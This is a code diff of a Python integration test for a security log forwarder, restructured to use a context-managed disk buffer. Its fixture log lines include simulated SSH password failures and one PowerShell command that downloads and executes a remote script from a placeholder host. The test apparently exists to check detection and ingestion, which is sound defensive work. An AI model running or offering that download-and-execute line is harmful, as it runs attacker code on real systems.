@@ -102,55 +102,54 @@ def test_section_17_first_production_milestone(setup_db):
             buffer_dir=buffer_dir,
         )
         tailer = FileTailerCollector(file_path=tmp_log_path, source_name="Linux Audit")
-        fwd_buffer = DiskBoundedQueue(buffer_dir=buffer_dir, max_events=1000)
+        with DiskBoundedQueue(buffer_dir=buffer_dir, max_events=1000) as fwd_buffer:
+            # ---------------------------------------------------------
+            # Step 4: Append Genuine Auth Failure & Suspicious Execution Lines
+            # ---------------------------------------------------------
+            attacker_ip = f"198.51.100.{random.randint(110, 250)}"
+            raw_log_lines = [
+                f"Mar 15 10:14:22 prod-sec-node-01 sshd[8412]: Failed password for invalid user admin from {attacker_ip} port 42312 ssh2\n",
+                f"Mar 15 10:14:24 prod-sec-node-01 sshd[8414]: Failed password for invalid user admin from {attacker_ip} port 42314 ssh2\n",
+                f"Mar 15 10:14:26 prod-sec-node-01 sshd[8416]: Failed password for invalid user admin from {attacker_ip} port 42316 ssh2\n",
+                f"Mar 15 10:14:28 prod-sec-node-01 sshd[8418]: Failed password for invalid user admin from {attacker_ip} port 42318 ssh2\n",
+                f"Mar 15 10:14:30 prod-sec-node-01 sshd[8420]: Failed password for invalid user admin from {attacker_ip} port 42320 ssh2\n",
+                f"Mar 15 10:14:35 prod-sec-node-01 auditd[9122]: powershell.exe -NoProfile -ExecutionPolicy Bypass -Command IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.99/payload.ps1')\n",
+            ]
+            with open(tmp_log_path, "a", encoding="utf-8") as f:
+                for line in raw_log_lines:
+                    f.write(line)
+                f.flush()
 
-        # ---------------------------------------------------------
-        # Step 4: Append Genuine Auth Failure & Suspicious Execution Lines
-        # ---------------------------------------------------------
-        attacker_ip = f"198.51.100.{random.randint(110, 250)}"
-        raw_log_lines = [
-            f"Mar 15 10:14:22 prod-sec-node-01 sshd[8412]: Failed password for invalid user admin from {attacker_ip} port 42312 ssh2\n",
-            f"Mar 15 10:14:24 prod-sec-node-01 sshd[8414]: Failed password for invalid user admin from {attacker_ip} port 42314 ssh2\n",
-            f"Mar 15 10:14:26 prod-sec-node-01 sshd[8416]: Failed password for invalid user admin from {attacker_ip} port 42316 ssh2\n",
-            f"Mar 15 10:14:28 prod-sec-node-01 sshd[8418]: Failed password for invalid user admin from {attacker_ip} port 42318 ssh2\n",
-            f"Mar 15 10:14:30 prod-sec-node-01 sshd[8420]: Failed password for invalid user admin from {attacker_ip} port 42320 ssh2\n",
-            f"Mar 15 10:14:35 prod-sec-node-01 auditd[9122]: powershell.exe -NoProfile -ExecutionPolicy Bypass -Command IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.99/payload.ps1')\n",
-        ]
-        with open(tmp_log_path, "a", encoding="utf-8") as f:
-            for line in raw_log_lines:
-                f.write(line)
-            f.flush()
+            # ---------------------------------------------------------
+            # Step 5: Forwarder Buffers & Securely Transmits Log Lines
+            # ---------------------------------------------------------
+            collected_events = tailer.collect()
+            assert len(collected_events) == 6, f"Expected 6 events from file tailer, got {len(collected_events)}"
 
-        # ---------------------------------------------------------
-        # Step 5: Forwarder Buffers & Securely Transmits Log Lines
-        # ---------------------------------------------------------
-        collected_events = tailer.collect()
-        assert len(collected_events) == 6, f"Expected 6 events from file tailer, got {len(collected_events)}"
+            for ev in collected_events:
+                fwd_buffer.enqueue(ev)
 
-        for ev in collected_events:
-            fwd_buffer.enqueue(ev)
+            batch = fwd_buffer.get_batch(batch_size=100)
+            assert len(batch) == 6
 
-        batch = fwd_buffer.get_batch(batch_size=100)
-        assert len(batch) == 6
-
-        # Transmit batch via HTTP POST with cryptographic token
-        ingest_headers = {
-            "Authorization": f"Bearer {secret_token}",
-            "Content-Type": "application/json",
-        }
-        ingest_payload = {
-            "batchId": "BATCH-PROD-001",
-            "events": batch,
-        }
-        ingest_resp = client.post(
-            f"/api/v1/forwarders/{forwarder_id}/events",
-            json=ingest_payload,
-            headers=ingest_headers,
-        )
-        assert ingest_resp.status_code == 200, f"Ingestion failed: {ingest_resp.text}"
-        ingest_data = ingest_resp.json()
-        assert ingest_data["persisted"] == 6
-        fwd_buffer.acknowledge_batch(len(batch))
+            # Transmit batch via HTTP POST with cryptographic token
+            ingest_headers = {
+                "Authorization": f"Bearer {secret_token}",
+                "Content-Type": "application/json",
+            }
+            ingest_payload = {
+                "batchId": "BATCH-PROD-001",
+                "events": batch,
+            }
+            ingest_resp = client.post(
+                f"/api/v1/forwarders/{forwarder_id}/events",
+                json=ingest_payload,
+                headers=ingest_headers,
+            )
+            assert ingest_resp.status_code == 200, f"Ingestion failed: {ingest_resp.text}"
+            ingest_data = ingest_resp.json()
+            assert ingest_data["persisted"] == 6
+            fwd_buffer.acknowledge_batch(len(batch))
 
     # Clean up temp file
     if os.path.exists(tmp_log_path):
